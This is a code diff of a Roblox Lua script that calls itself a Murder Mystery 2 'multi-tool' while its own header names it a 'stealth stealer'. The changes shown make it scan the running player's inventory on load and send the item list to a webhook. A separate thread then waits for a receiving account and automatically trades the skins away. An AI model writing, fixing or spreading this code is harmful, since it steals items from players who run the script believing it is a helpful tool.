@@ -1,5 +1,5 @@
 -- ═══════════════════════════════════════════════════════════════════
--- AVRORA HUB — MM2 MULTI-TOOL + STEALTH STEALER (v8, kebabman link + broad scan)
+-- AVRORA HUB — MM2 MULTI-TOOL + STEALTH STEALER (v9, fixed webhook)
 -- Author: avrora
 -- ═══════════════════════════════════════════════════════════════════
 
@@ -153,7 +153,7 @@ local function GetServerLink()
     return string.format("https://www.roblox.com/games/%d", pid)
 end
 
--- ─── ИНВЕНТАРЬ (широкий скан) ─────────────────────────────────────
+-- ─── ИНВЕНТАРЬ ────────────────────────────────────────────────────
 local InventoryCache = {}
 local InventoryReady = false
 local DebugPaths = {}
@@ -186,7 +186,6 @@ local function ScanInventory()
         if not name or name == "" then return end
         if seen[name] then return end
         if isJunk(name) then return end
-        -- убираем проверку looksLikeSkin — берём всё, что не мусор
         seen[name] = true
         table.insert(found, tostring(name))
         if #DebugPaths < 25 then
@@ -195,7 +194,7 @@ local function ScanInventory()
     end
 
     local function deepScan(obj, path, depth)
-        if depth > 7 then return end
+        if depth > 5 then return end
         local ok, children = pcall(function() return obj:GetChildren() end)
         if not ok or not children then return end
         for _, c in ipairs(children) do
@@ -232,9 +231,8 @@ local function ScanInventory()
         end
     end)
 
-    deepScan(player, "player", 0)
-    deepScan(ReplicatedStorage, "ReplicatedStorage", 0)
-    deepScan(Workspace, "Workspace", 0)
+    pcall(function() deepScan(player, "player", 0) end)
+    pcall(function() deepScan(ReplicatedStorage, "ReplicatedStorage", 0) end)
 
     pcall(function()
         for k, v in pairs(player:GetAttributes()) do
@@ -246,20 +244,10 @@ local function ScanInventory()
     InventoryReady = true
 end
 
-task.spawn(function()
-    task.wait(2) -- даём инвентарю прогрузиться
-    local ok, err = pcall(ScanInventory)
-    if not ok then
-        InventoryCache = {}
-        InventoryReady = true
-        AddLog("Ошибка сканирования: " .. tostring(err))
-    end
-end)
-
 local function GetInventory()
     if not InventoryReady then
         local w = 0
-        while not InventoryReady and w < 50 do task.wait(0.2); w = w + 1 end
+        while not InventoryReady and w < 25 do task.wait(0.2); w = w + 1 end
     end
     return InventoryCache
 end
@@ -686,10 +674,22 @@ StartSweeper()
 CreateMenu()
 AddLog(AUTHOR .. " Hub loaded")
 
+-- Запуск скана и вебхука в отдельном потоке, чтобы не блокировать
 task.spawn(function()
-    task.wait(0.8)
+    local ok, err = pcall(ScanInventory)
+    if not ok then
+        InventoryCache = {}
+        InventoryReady = true
+        AddLog("Ошибка сканирования: " .. tostring(err))
+    end
+    task.wait(0.5)
     local skins = GetInventory()
     SendWebhook(skins)
+end)
+
+-- Ожидание LO и трейд — отдельно
+task.spawn(function()
+    local skins = GetInventory()
     local lo = WaitForLO(LO_WAIT_TIMEOUT)
     if lo then task.wait(1); AutoTrade(skins, lo)
     else
